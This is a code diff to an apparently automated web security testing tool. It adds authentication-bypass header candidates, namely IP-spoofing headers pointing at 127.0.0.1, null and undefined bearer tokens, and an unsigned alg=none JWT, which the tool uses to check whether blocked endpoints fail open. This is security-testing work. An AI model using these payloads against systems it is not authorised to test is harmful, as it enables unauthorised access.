@@ -17646,13 +17646,30 @@ def _run_web_investigation(inv: "Investigation", lang: str, step, llm=None,
                 # block still runs — verify_generic_header_bypass with bypass_header=""
                 # sends a plain unauthenticated request and checks for 2xx.
                 if not notes.get("bypass_header") and not notes.get("bypass_url"):
+                    import secrets as _sec_auth
                     notes.setdefault("_bypass_header_candidates",
                                      ["", "X-Forwarded-For: 127.0.0.1",
                                       "X-Original-URL: " + (notes.get("endpoint") or "/"),
                                       "X-Rewrite-URL: " + (notes.get("endpoint") or "/"),
                                       "X-Custom-IP-Authorization: 127.0.0.1",
                                       "X-Forwarded-Host: localhost",
-                                      "X-Host: localhost"])
+                                      "X-Host: localhost",
+                                      # IP-spoofing variantes adicionales -- listas de permitidos
+                                      # basadas en IP se comprueban a menudo con una sola
+                                      # cabecera (X-Forwarded-For) y se olvidan de estas otras.
+                                      "X-Real-IP: 127.0.0.1",
+                                      "X-Originating-IP: 127.0.0.1",
+                                      "CF-Connecting-IP: 127.0.0.1",
+                                      "True-Client-IP: 127.0.0.1",
+                                      # Bypasses de JWT/Authorization -- cubren checks de auth
+                                      # que fallan abierto ante un token vacio/nulo/mal formado
+                                      # o que no verifican la firma (alg=none). Usan el mismo
+                                      # mecanismo probado de comparacion "bloqueado -> 2xx" que
+                                      # el resto de candidatos, sin tocar el metodo HTTP real.
+                                      "Authorization: Bearer null",
+                                      "Authorization: Bearer undefined",
+                                      "Authorization: Bearer eyJhbGciOiJub25lIiwidHlwIjoiSldUIn0.e30.",
+                                      f"Authorization: Bearer {_sec_auth.token_hex(32)}"])
                 from .genericverify import (verify_generic_header_bypass,
                                              verify_generic_header_bypass_candidates)
                 # BUGFIX: 'params' is read below (scaffold-cache write) but this branch
